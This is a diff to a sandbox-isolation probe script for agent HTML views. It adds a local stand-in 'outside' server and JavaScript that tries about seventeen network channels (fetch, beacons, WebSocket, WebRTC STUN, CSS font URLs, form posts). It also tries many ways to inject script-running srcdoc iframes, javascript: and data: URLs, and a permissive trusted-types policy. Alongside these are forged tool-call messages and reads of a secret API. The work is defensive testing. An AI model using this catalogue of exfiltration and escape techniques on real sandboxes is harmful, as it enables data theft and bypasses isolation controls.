@@ -8,9 +8,11 @@ and checks what the views could reach.
 
 Usage (from the repository root):
 
-    uv run python scripts/view-isolation/serve.py 18500 18501 18502
+    uv run python scripts/view-isolation/serve.py 18500 18501 18502 18503
 
-The arguments are the UI port and the two sandbox ports. The script prints
+The arguments are the UI port, the two sandbox ports and the port of a stand-in
+of the internet (TCP and UDP). It counts each request, each connection of a
+WebSocket and each packet of WebRTC that a view sends to it (TASK-317). The script prints
 ``ready`` when it listens. No test runs it: after a change of
 ``SandboxOrigins``, start it by hand.
 
@@ -66,6 +68,59 @@ t("top navigation", () => { top.location = "UI_ORIGIN/api/secret?top"; return "a
 // A forged JSON-RPC request to the UI, from the view window itself.
 top.postMessage({jsonrpc: "2.0", id: 99, method: "tools/call",
   params: {name: "forged", arguments: {}}}, "*");
+// Each way to an address outside (TASK-317). The stand-in counts what arrives.
+const OUT = "OUT_ORIGIN";
+function ways(OUT) {
+  const add = (tag, set) => document.documentElement.appendChild(Object.assign(document.createElement(tag), set));
+  const tries = [
+    () => fetch(OUT + "/fetch").catch(() => 0),
+    () => navigator.sendBeacon(OUT + "/beacon", "x"),
+    () => new WebSocket(OUT.replace("http", "ws") + "/socket"),
+    () => new EventSource(OUT + "/events"),
+    () => { const x = new XMLHttpRequest(); x.open("GET", OUT + "/xhr"); x.send(); },
+    () => import(OUT + "/import.js").catch(() => 0),
+    () => new Worker(OUT + "/worker.js"),
+    () => add("img", {src: OUT + "/img"}),
+    () => add("script", {src: OUT + "/script.js"}),
+    () => add("link", {rel: "stylesheet", href: OUT + "/style.css"}),
+    () => add("link", {rel: "prefetch", href: OUT + "/prefetch"}),
+    () => add("link", {rel: "preconnect", href: OUT}),
+    () => add("iframe", {src: OUT + "/frame"}),
+    () => add("video", {src: OUT + "/video"}),
+    () => add("object", {data: OUT + "/object"}),
+    () => add("style", {textContent: "@font-face{font-family:q;src:url(" + OUT + "/font)}html{font-family:q;background:url(" + OUT + "/css-img)}"}),
+    () => {
+      const c = new RTCPeerConnection({iceServers: [{urls: "stun:" + OUT.slice(7)}]});
+      c.createDataChannel("x");
+      c.createOffer().then((o) => c.setLocalDescription(o));
+    },
+  ];
+  for (const go of tries) try { go(); } catch (e) {}
+}
+ways(OUT);
+// The same from a new window inside the view: each way to make one that runs a script.
+const ATTR = "src" + "doc";
+const CHILD = "<script>(" + ways + ")('" + OUT + "/inner')<" + "/script>";
+const FRAME = "<iframe " + ATTR + '="' + CHILD.replace(/&/g, "&amp;").replace(/"/g, "&quot;") + '"></iframe>';
+const root = document.documentElement;
+const div = () => root.appendChild(document.createElement("div"));
+const frame = (set) => { const f = document.createElement("iframe"); set(f); root.appendChild(f); };
+t("frame by property", () => frame((f) => { f[ATTR] = CHILD; }));
+t("frame by attribute", () => frame((f) => f.setAttribute(ATTR, CHILD)));
+t("frame by attribute NS", () => frame((f) => f.setAttributeNS(null, ATTR, CHILD)));
+t("frame by attribute node", () => frame((f) => {
+  const a = document.createAttribute(ATTR); a.value = CHILD; f.setAttributeNode(a); }));
+t("frame by a moved attribute node", () => frame((f) => {
+  const a = document.createAttribute(ATTR); f.setAttributeNode(a); a.value = CHILD; }));
+t("frame by innerHTML", () => { div().innerHTML = FRAME; });
+t("frame by setHTMLUnsafe", () => { div().setHTMLUnsafe(FRAME); });
+t("frame by fragment", () => div().append(document.createRange().createContextualFragment(FRAME)));
+t("frame by parser", () => div().append(document.adoptNode(new DOMParser().parseFromString(FRAME, "text/html").body.firstChild)));
+t("frame by document.write", () => document.write(FRAME));
+t("new policy", () => trustedTypes.createPolicy("default", {createHTML: (x) => x}));
+for (const src of ["javascript:(" + ways + ")('" + OUT + "/js')", "data:text/html," + encodeURIComponent(CHILD)])
+  try { frame((f) => { f.src = src; }); } catch (e) {}
+t("innerHTML still works", () => { const d = div(); d.innerHTML = "<b>ok</b>"; return d.textContent; });
 // A message to the view of the other agent.
 t("post to sibling view", () => {
   const other = [...Array(top.frames.length).keys()]
@@ -90,6 +145,11 @@ Promise.allSettled([
   // Navigation probes, after the report.
   setTimeout(() => {
     try {
+      const out = document.createElement("form");
+      out.method = "post";
+      out.action = OUT + "/form";
+      document.body.appendChild(out);
+      out.submit();
       const form = document.createElement("form");
       form.method = "post";
       form.action = "UI_ORIGIN/api/secret?form";
@@ -141,9 +201,10 @@ def _origin(port: int) -> str:
     return f"http://{HOST_ADDRESS}:{port}"
 
 
-def _view(name: str, sandbox: str, ui: str) -> str:
+def _view(name: str, sandbox: str, ui: str, outside: str) -> str:
     return (
         VIEW.replace("UI_ORIGIN", ui)
+        .replace("OUT_ORIGIN", outside)
         .replace("SB_ORIGIN", sandbox)
         .replace("NAME", name)
     )
@@ -164,12 +225,36 @@ def proxy_url(origins: SandboxOrigins, name: str, sandbox: str, ui: str) -> str:
     return f"{sandbox}{PROXY_PATH}?t={origins.tokens.make(f'agent-{name}', ui)}"
 
 
-async def main(ui_port: int, port_a: int, port_b: int) -> None:
+class _Packets(asyncio.DatagramProtocol):
+    def __init__(self, hits: list[str]) -> None:
+        self.hits = hits
+
+    def datagram_received(self, data: bytes, _addr: tuple[str, int]) -> None:
+        self.hits.append(f"outside: WebRTC packet of {len(data)} bytes")
+
+
+async def _outside(port: int, hits: list[str]) -> None:
+    async def hit(reader: asyncio.StreamReader, writer: asyncio.StreamWriter) -> None:
+        line = (await reader.readline()).decode(errors="replace").strip()
+        hits.append(f"outside: {line or 'a connection'}")
+        writer.close()
+
+    await asyncio.start_server(hit, HOST_ADDRESS, port)
+    await asyncio.get_running_loop().create_datagram_endpoint(
+        lambda: _Packets(hits), local_addr=(HOST_ADDRESS, port)
+    )
+
+
+async def main(ui_port: int, port_a: int, port_b: int, port_out: int) -> None:
     hits: list[str] = []
     ui = _origin(ui_port)
     sandboxes = {"a": _origin(port_a), "b": _origin(port_b)}
-    views = {name: _view(name, origin, ui) for name, origin in sandboxes.items()}
+    views = {
+        name: _view(name, origin, ui, _origin(port_out))
+        for name, origin in sandboxes.items()
+    }
     host = HOST.replace("HTML_VIEWS", json.dumps(views).replace("</", "<\\/"))
+    await _outside(port_out, hits)
     origins = sandbox_origins()
     await origins._listen("agent-a", port_a)
     await origins._listen("agent-b", port_b)
@@ -209,4 +294,4 @@ async def main(ui_port: int, port_a: int, port_b: int) -> None:
 
 
 if __name__ == "__main__":
-    asyncio.run(main(*(int(a) for a in sys.argv[1:4])))
+    asyncio.run(main(*(int(a) for a in sys.argv[1:5])))
